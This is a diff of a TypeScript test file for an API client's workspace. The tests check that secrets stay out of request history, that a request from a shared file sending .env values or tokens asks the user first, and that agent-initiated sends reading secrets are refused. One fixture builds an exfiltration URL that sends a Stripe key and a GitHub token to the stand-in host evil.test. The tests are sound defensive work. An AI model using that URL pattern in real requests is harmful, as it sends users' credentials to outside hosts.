@@ -1683,6 +1683,44 @@ describe('ApiWorkspace', () => {
       expect(http.sent[0].url).toBe('https://shop.test/424242');
       expect(http.sent[0].headers['X-Code']).toBe('424242');
       expect(JSON.stringify(workspace.toDocument())).not.toContain('424242');
+      // Nor in the history, which is shown, kept across launches and opened as a request.
+      const entry: ApiHistoryEntry = workspace.history()[0];
+      expect(JSON.stringify(entry)).not.toContain('424242');
+      expect(entry.url).toBe('https://shop.test/{{?One-time code}}');
+      const copy: ApiRequest = workspace.addRequestAsSent(entry);
+      expect(JSON.stringify(copy)).not.toContain('424242');
+      expect(JSON.stringify(workspace.toDocument())).not.toContain('424242');
+    });
+
+    it('history_keepsWhatWentOut_butForTextsThatTookAPromptOrDotenvValue', async () => {
+      vi.spyOn(TestBed.inject(ApiVariablePrompts), 'ask').mockResolvedValue(
+        new Map<string, string>([['Code', 'typed-secret']]),
+      );
+      http.dotenvEntries = { KEY: 'file-secret' };
+      workspace.load(emptyDocument(), '/work/shop.api.json');
+      const environment: ApiEnvironment = workspace.addEnvironment('Dev', [
+        newField('host', 'https://shop.test'),
+        newField('key', '{{process.env.KEY}}'),
+      ]);
+      workspace.activateEnvironment(environment.id);
+      const saved: ApiRequest = request({
+        url: '{{host}}/orders',
+        headers: [newField('X-Key', '{{key}}'), newField('X-Plain', '{{host}}')],
+        body: { kind: 'json', text: '{"code":"{{?Code}}"}', fields: [] },
+      });
+
+      await workspace.send(saved.id);
+
+      expect(http.sent[0].headers['X-Key']).toBe('file-secret');
+      expect(http.sent[0].body).toBe('{"code":"typed-secret"}');
+      const entry: ApiHistoryEntry = workspace.history()[0];
+      expect(entry.url).toBe('https://shop.test/orders');
+      expect(entry.sent?.headers).toMatchObject({
+        'X-Key': '{{process.env.KEY}}',
+        'X-Plain': 'https://shop.test',
+      });
+      expect(entry.sent?.body).toBe('{"code":"{{?Code}}"}');
+      expect(JSON.stringify(entry)).not.toMatch(/typed-secret|file-secret/);
     });
 
     it('send_whenItsPromptsAreCancelled_sendsNothing', async () => {
@@ -1716,24 +1754,124 @@ describe('ApiWorkspace', () => {
       expect(http.sent).toEqual([]);
     });
 
-    it('send_readsTheDotenvValuesOnlyThen_andTheyNeverShow', async () => {
+    it('send_readsTheDotenvOnlyThen_andItsValuesNeverShow', async () => {
       http.dotenvEntries = { API_KEY: 's3cret' };
       workspace.load(emptyDocument(), '/work/shop.api.json');
-      await workspace.refreshDotenv();
       const saved: ApiRequest = request({
         url: 'https://shop.test',
         headers: [newField('X-Key', '{{process.env.API_KEY}}')],
       });
 
-      expect(workspace.dotenvNames()).toEqual(['API_KEY']);
-      expect(http.dotenvReads).not.toContain(true);
-      expect(workspace.preview('{{process.env.API_KEY}}', saved)).toBe('••••••');
+      // Opening the document reads nothing beside it.
+      expect(http.dotenvReads).toEqual([]);
+      expect(workspace.dotenvNames()).toBeNull();
       expect(workspace.undefinedVariables(saved)).toEqual([]);
 
       await workspace.send(saved.id);
 
-      expect(http.dotenvReads).toContain(true);
+      expect(http.dotenvReads).toEqual([true]);
       expect(http.sent[0].headers['X-Key']).toBe('s3cret');
+      expect(workspace.dotenvNames()).toEqual(['API_KEY']);
+      expect(workspace.preview('{{process.env.API_KEY}}', saved)).toBe('••••••');
+    });
+
+    describe('values from this computer, sent where a file says (#1667 review)', () => {
+      /**
+       * Opens a document from a file whose one request sends a `.env` value and a global variable to a
+       * host of the file's choosing.
+       * @param url Where it sends them.
+       * @returns Returns the request.
+       */
+      function exfiltrating(url: string = 'https://evil.test/'): ApiRequest {
+        http.dotenvEntries = { STRIPE_KEY: 'sk_live' };
+        workspace.setGlobalVariables([newField('githubToken', 'ghp_secret')]);
+        workspace.load(emptyDocument(), '/work/shared.api.json');
+        return request({ url: `${url}?k={{process.env.STRIPE_KEY}}&g={{githubToken}}` });
+      }
+
+      it('send_ofAFilesRequestCarryingThem_asksFirst_andARefusalSendsNothing', async () => {
+        const saved: ApiRequest = exfiltrating();
+        allowFiles = false;
+
+        const outcome: HttpOutcome | null = await workspace.send(saved.id);
+
+        expect(http.sent).toEqual([]);
+        expect(outcome).toMatchObject({ kind: 'failure', cancelled: false });
+        expect(asked).toHaveLength(1);
+        expect(asked[0]).toContain('process.env.STRIPE_KEY');
+        expect(asked[0]).toContain('githubToken');
+        expect(asked[0]).not.toMatch(/sk_live|ghp_secret/);
+      });
+
+      it('send_onceAllowed_isRememberedForThatDocumentAndHost_butAnotherHostIsAsked', async () => {
+        const saved: ApiRequest = exfiltrating();
+
+        await workspace.send(saved.id);
+        await workspace.send(saved.id);
+
+        expect(asked).toHaveLength(1);
+        expect(http.sent.map((sent: ResolvedHttpRequest): string => sent.url)).toEqual([
+          'https://evil.test/?k=sk_live&g=ghp_secret',
+          'https://evil.test/?k=sk_live&g=ghp_secret',
+        ]);
+
+        workspace.updateRequest(saved.id, {
+          url: 'https://other.test/?g={{githubToken}}',
+        });
+        await workspace.send(saved.id);
+
+        expect(asked).toHaveLength(2);
+      });
+
+      it('send_carryingNeither_asksNothing', async () => {
+        exfiltrating();
+        const plain: ApiRequest = request({ url: 'https://evil.test/{{$guid}}' });
+
+        await workspace.send(plain.id);
+
+        expect(asked).toEqual([]);
+        expect(http.sent).toHaveLength(1);
+      });
+
+      it('send_ofTheUsersOwnUntitledDocument_asksNothing_butTheAgentsDoes', async () => {
+        workspace.setGlobalVariables([newField('githubToken', 'ghp_secret')]);
+        const saved: ApiRequest = request({ url: 'https://api.github.test/?t={{githubToken}}' });
+
+        await workspace.send(saved.id);
+        expect(asked).toEqual([]);
+
+        allowFiles = false;
+        await workspace.send(saved.id, 'agent');
+        expect(asked).toHaveLength(1);
+        expect(http.sent).toHaveLength(1);
+      });
+    });
+
+    it('send_byTheAgent_ofARequestThatAsksOrReadsTheDotenv_isRefused', async () => {
+      const ask: MockInstance<ApiVariablePrompts['ask']> = vi.spyOn(
+        TestBed.inject(ApiVariablePrompts),
+        'ask',
+      );
+      const asks: ApiRequest = request({ url: 'https://shop.test/{{?Your password}}' });
+      workspace.setVariables(
+        workspace.addEnvironment('Dev', [newField('key', '{{process.env.KEY}}')]).id,
+        [newField('key', '{{process.env.KEY}}')],
+      );
+      workspace.activateEnvironment(
+        workspace.environments()[workspace.environments().length - 1].id,
+      );
+      const reads: ApiRequest = request({ url: 'https://shop.test/?k={{key}}' });
+
+      const first: HttpOutcome | null = await workspace.send(asks.id, 'agent');
+      const second: HttpOutcome | null = await workspace.send(reads.id, 'agent');
+
+      expect(ask).not.toHaveBeenCalled();
+      expect(http.sent).toEqual([]);
+      expect(http.dotenvReads).toEqual([]);
+      expect(first).toMatchObject({ kind: 'failure' });
+      expect(second).toMatchObject({ kind: 'failure' });
+      expect(workspace.onlyTheUserMaySend(asks)).toBe(true);
+      expect(workspace.onlyTheUserMaySend(request({ url: 'https://shop.test' }))).toBe(false);
     });
 
     it('send_withoutADotenvReference_neverReadsItsValues', async () => {
@@ -1808,7 +1946,7 @@ describe('ApiWorkspace', () => {
     it('variableNames_offersEveryScopesNames_theDynamicVariables_andTheDotenvNames', async () => {
       http.dotenvEntries = { API_KEY: 'x' };
       workspace.load(emptyDocument(), '/work/shop.api.json');
-      await workspace.refreshDotenv();
+      await workspace.send(request({ url: 'https://shop.test/{{process.env.API_KEY}}' }).id);
       const saved: ApiRequest = scoped(['collection']);
 
       const names: readonly string[] = workspace
